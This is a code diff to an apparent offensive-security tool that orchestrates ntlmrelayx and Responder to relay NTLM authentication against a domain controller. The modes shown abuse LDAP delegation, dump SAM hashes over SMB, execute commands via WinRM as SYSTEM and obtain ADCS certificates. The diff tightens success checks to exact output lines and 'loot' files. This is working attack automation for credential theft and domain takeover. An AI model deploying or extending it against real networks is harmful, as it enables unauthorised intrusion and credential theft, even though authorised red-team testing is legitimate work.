@@ -87,22 +87,26 @@ _MODE_SPECS: dict[str, dict[str, Any]] = {
     "ldap": {
         "url": "ldap://{dc_ip}",
         "extra": ["--delegate-access"],
-        "markers": ("delegation", "delegate", "ldap session", "addcomputer"),
+        "markers": (
+            "Delegation rights modified successfully!",
+            "Delegation rights modified succesfully!",
+            "Computer account created successfully",
+        ),
     },
     "smb": {
         "url": "smb://{dc_ip}",
         "extra": ["-smb2support"],
-        "markers": ("sam hashes", "serviceaccount", "administrator", "relayed to"),
+        "markers": ("Administrator:500:", "aad3b435b51404ee", "Executed specified command on host"),
     },
     "winrm": {
         "url": "http://{dc_ip}@5985/wsman",
         "extra": ["-c", "whoami"],
-        "markers": ("executed command", "nt authority\\system", "callback received"),
+        "markers": ("Executed specified command on host", "NT AUTHORITY\\SYSTEM"),
     },
     "adcs": {
         "url": "http://{ca_ip}/certsrv/certfnsh.asp",
         "extra": ["--adcs", "--template", "{template}"],
-        "markers": ("certificate", "adcs", "pfx", "esc8"),
+        "markers": ("Certificate saved in", "GOT CERTIFICATE", "Successfully requested certificate"),
     },
 }
 
@@ -226,10 +230,41 @@ def find_responder_dir() -> Path | None:
     return None
 
 
-def evaluate_capture(mode: str, log_text: str) -> bool:
-    """Return True when a relay log carries a typed success marker."""
+def _loot_files(loot_dir: Path | str | None, since_epoch: float = 0.0) -> list[Path]:
+    """Return non-empty relay artefacts written after the listener started."""
+    if not loot_dir:
+        return []
+    root = Path(loot_dir)
+    if not root.is_dir():
+        return []
+    found: list[Path] = []
+    for path in root.rglob("*"):
+        try:
+            if not path.is_file() or path.stat().st_size <= 0:
+                continue
+            if since_epoch and path.stat().st_mtime < since_epoch:
+                continue
+        except OSError:
+            continue
+        found.append(path)
+    return sorted(found)
+
+
+def evaluate_capture(
+    mode: str,
+    log_text: str,
+    loot_dir: Path | str | None = None,
+    since_epoch: float = 0.0,
+) -> bool:
+    """Return True when the relay produced loot or an exact success line.
+
+    Loot under ``-of`` is the primary oracle. Startup warnings that merely
+    contain words like ``delegation`` or ``certificate`` must not pass.
+    """
     if mode not in _MODE_SPECS:
         return False
+    if _loot_files(loot_dir, since_epoch):
+        return True
     lowered = str(log_text or "").lower()
     return any(str(marker).lower() in lowered for marker in _MODE_SPECS[mode]["markers"])
 
@@ -330,6 +365,8 @@ def start(
     targets.write_text(url + "\n", encoding="utf-8")
     argv = relay_argv(mode, relay_ip, targets, sessions, template)
     relay_log = directory / "ntlmrelayx.log"
+    started_epoch = time.time()
+    log_offset = relay_log.stat().st_size if relay_log.is_file() else 0
     pids: list[int] = []
     processes: list[Any] = []
     process = spawn(argv, relay_log)
@@ -365,6 +402,9 @@ def start(
         "relay_log": str(relay_log),
         "responder_log": str(responder_log),
         "responder_copy": responder_copy,
+        "loot_dir": str(sessions / "relay" / "loot"),
+        "log_offset": log_offset,
+        "started_epoch": started_epoch,
         "started_at": datetime.now(UTC).strftime("%Y-%m-%dT%H:%M:%SZ"),
     }
     write_state(directory, state)
@@ -409,11 +449,21 @@ def collect(
     if not state:
         raise ValueError(f"no listener state under {directory}; run start first")
     log_path = Path(state.get("relay_log", "") or directory / "ntlmrelayx.log")
+    loot_dir = Path(state.get("loot_dir", "") or Path(sessions_dir) / "relay" / "loot")
+    since_epoch = float(state.get("started_epoch", 0) or 0)
+    log_offset = int(state.get("log_offset", 0) or 0)
     deadline = time.monotonic() + max(0, int(wait_sec))
     success = False
     while True:
-        text = log_path.read_text(encoding="utf-8", errors="replace") if log_path.is_file() else ""
-        if evaluate_capture(mode, text):
+        text = ""
+        if log_path.is_file():
+            try:
+                with log_path.open("rb") as handle:
+                    handle.seek(max(0, log_offset))
+                    text = handle.read().decode("utf-8", errors="replace")
+            except OSError:
+                text = ""
+        if evaluate_capture(mode, text, loot_dir, since_epoch):
             success = True
             break
         pids = [int(pid) for pid in state.get("pids", []) if str(pid).isdigit()]
@@ -431,6 +481,7 @@ def collect(
         "target_url": str(state.get("target_url", "")),
         "relay_ip": str(state.get("relay_ip", "")),
         "markers": list(_MODE_SPECS[mode]["markers"]),
+        "loot": [str(path) for path in _loot_files(loot_dir, since_epoch)],
         "log": str(log_path),
         "finished_at": finished,
     }
